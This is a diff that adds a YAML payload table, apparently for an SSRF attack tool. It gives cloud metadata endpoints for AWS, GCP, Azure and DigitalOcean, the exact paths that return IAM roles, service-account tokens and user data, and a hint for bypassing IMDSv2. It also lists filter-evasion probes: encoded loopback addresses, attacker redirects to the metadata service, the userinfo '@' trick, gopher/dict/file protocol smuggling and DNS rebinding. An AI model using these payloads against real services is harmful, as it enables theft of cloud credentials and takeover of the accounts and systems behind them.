@@ -1,0 +1,24 @@
+# Cloud metadata endpoints (§3.1 hop support, §4.4-D ssrf): per-cloud table.
+metadata:
+  - cloud: aws
+    imds: "http://169.254.169.254/latest/meta-data/"
+    imv2_note: "IMDSv2 requires PUT token header first; try header-reflection through the sink"
+    credential_path: "/latest/meta-data/iam/security-credentials/<role>"
+    user_data: "/latest/meta-data/user-data"
+  - cloud: gcp
+    imds: "http://metadata.google.internal/computeMetadata/v1/"
+    headers: {Metadata-Flavor: Google}
+    credential_path: "/instance/service-accounts/default/token"
+  - cloud: azure
+    imds: "http://169.254.169.254/metadata/instance"
+    headers: {Metadata: "true"}
+    credential_path: "/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/"
+  - cloud: digitalocean
+    imds: "http://169.254.169.254/metadata/v1/"
+    credential_path: "none (vendor data)"
+egress_probes:
+  - "alternate IP forms: 0x7f000001, 2130706433, 017700000001, 127.1, [::1]"
+  - "redirect hop: attacker 302 -> metadata"
+  - "userinfo trick: http://expected-host@169.254.169.254/"
+  - "protocol smuggling: gopher://, dict://, file://"
+  - "dns rebinding / short-lived dns names (blind cases)"
